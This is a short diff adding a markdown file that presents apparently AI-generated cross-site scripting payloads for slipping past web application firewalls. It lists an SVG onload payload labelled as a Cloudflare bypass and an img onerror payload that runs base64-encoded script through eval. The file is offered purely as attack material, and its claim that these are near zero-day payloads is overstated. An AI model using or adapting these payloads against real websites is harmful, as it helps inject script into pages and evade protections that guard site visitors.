@@ -1,0 +1,5 @@
+# 🧠 AI Mutated Payloads for WAF Bypass (XSS)
+> **Goal**: Generate 'Zero-Day-ish' payloads that don't exist in public databases.
+
+<svg/onload=alert(1)> // WAF Bypass Cloudflare
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))> // Base64 execution bypass
